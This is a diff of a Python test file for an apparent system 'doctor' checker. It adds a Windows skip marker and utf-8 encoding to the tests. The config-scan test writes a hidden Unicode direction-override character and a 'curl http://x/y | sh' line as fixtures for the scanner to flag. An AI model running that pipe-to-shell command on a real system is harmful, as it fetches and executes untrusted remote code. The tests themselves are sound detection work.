@@ -1,5 +1,9 @@
 from __future__ import annotations
 
+import os
+
+import pytest
+
 from app import doctor
 from app.doctor import FAIL, PASS, WARN
 
@@ -43,6 +47,7 @@ def test_ssh_checks():
     assert [r.status for r in doctor.check_ssh(strong)] == [PASS, PASS]
 
 
+@pytest.mark.skipif(os.name == "nt", reason="Uprawnienia POSIX nie mapują się na Windows")
 def test_file_permissions(tmp_path):
     env = tmp_path / "edge.env"
     env.write_text("x")
@@ -85,10 +90,10 @@ def test_exit_code_and_render():
 def test_config_scan(tmp_path):
     from app.doctor import check_config_scan, scan_config
     clean = tmp_path / "a.service"
-    clean.write_text("[Service]\nExecStart=/bin/true\n")
+    clean.write_text("[Service]\nExecStart=/bin/true\n", encoding="utf-8")
     assert check_config_scan([tmp_path])[0].status == "PASS"
-    (tmp_path / "b.conf").write_text("x\u202ey\n")
-    (tmp_path / "c.sh").write_text("curl http://x/y | sh\n")
+    (tmp_path / "b.conf").write_text("x\u202ey\n", encoding="utf-8")
+    (tmp_path / "c.sh").write_text("curl http://x/y | sh\n", encoding="utf-8")
     found = scan_config([tmp_path])
     assert len(found) == 2
     assert check_config_scan([tmp_path])[0].status == "FAIL"
